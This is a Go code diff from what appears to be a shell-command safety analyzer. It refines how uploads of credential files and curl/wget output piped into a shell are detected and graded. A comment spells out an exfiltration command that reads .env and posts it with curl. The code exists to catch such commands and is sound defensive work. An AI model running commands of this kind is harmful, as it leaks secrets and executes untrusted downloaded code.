@@ -1412,8 +1412,8 @@ func effectReadFlowTo(result effects.Result, i int) (decide.ReadFlow, effects.Ta
 // cat .env > f && curl -d @f URL is the upload curl -d @.env URL is, and
 // takes the 1.0.10 rule of that plain spelling (GAP-1641). A read that is
 // only shown, copied or kept local raises nothing here (the 1.0.10 .env
-// reader still grades it), and a file of a protected credential class takes
-// its own read row (knownCredentialReadProof).
+// reader still grades it). A protected credential member keeps its separate
+// read row and also receives the exact upload proof when its content is sent.
 func knownCredentialFileUploadProof(result effects.Result, f *semanticpb.EffectFact) (decide.Proof, bool) {
 	if f == nil || f.GetKind() != string(effects.KindRead) || f.GetTargetState() != "known" ||
 		f.GetRoleState() != "known" || len(f.GetReasons()) != 0 {
@@ -1421,7 +1421,7 @@ func knownCredentialFileUploadProof(result effects.Result, f *semanticpb.EffectF
 	}
 	path := f.GetTarget().GetPath()
 	_, ok := actionfacts.MatchCredentialFileShape(path)
-	if !ok || decide.CredentialSet(effectCredentialMemberTail(path)) != "" {
+	if !ok {
 		return decide.Proof{}, false
 	}
 	flow, to := effectReadFlowTo(result, int(f.GetIndex())-1)
@@ -1557,7 +1557,9 @@ func effectFetchedScriptRule(result effects.Result) (ruleID string, noExec bool)
 		return "", false
 	}
 	for _, sink := range result.Effects {
-		if sink.Kind != effects.KindExec || sink.Data == nil ||
+		// Cond also marks command substitutions and uncertain variable shells.
+		// Only an actual shell control-flow condition makes this sink advisory.
+		if sink.Kind != effects.KindExec || sink.ControlCond || sink.Data == nil ||
 			sink.Data.Kind != effects.DataCode || len(sink.Data.Sources) != 1 {
 			continue
 		}
@@ -1579,21 +1581,32 @@ func effectFetchedScriptRule(result effects.Result) (ruleID string, noExec bool)
 			continue
 		}
 		fetch := result.Effects[source.Effect-1]
-		if fetch.Kind != effects.KindNetworkFetch ||
+		if fetch.Kind != effects.KindNetworkFetch || fetch.ControlCond ||
 			fetch.TargetState != effects.TargetStateKnown ||
 			fetch.RoleState != effects.RoleStateKnown ||
 			fetch.Target.Type != effects.TargetURL || fetch.Target.URL == "" ||
 			len(fetch.Reasons) != 0 {
 			continue
 		}
+		var candidate string
 		switch fetch.Origin.Program {
 		case "curl", "curl.exe":
-			return "CMD-PIPE-CURL", sink.Data.NoExec
+			candidate = "CMD-PIPE-CURL"
 		case "wget", "wget.exe":
-			return "CMD-PIPE-WGET", sink.Data.NoExec
+			candidate = "CMD-PIPE-WGET"
+		default:
+			continue
+		}
+		// An executing sink outranks an earlier syntax-only read of another
+		// fetched script. Keep the first advisory proof only if none executes.
+		if !sink.Data.NoExec {
+			return candidate, false
+		}
+		if ruleID == "" {
+			ruleID = candidate
 		}
 	}
-	return "", false
+	return ruleID, ruleID != ""
 }
 
 // A generic Windows shell call has no dialect hint. Its ordinary reading is
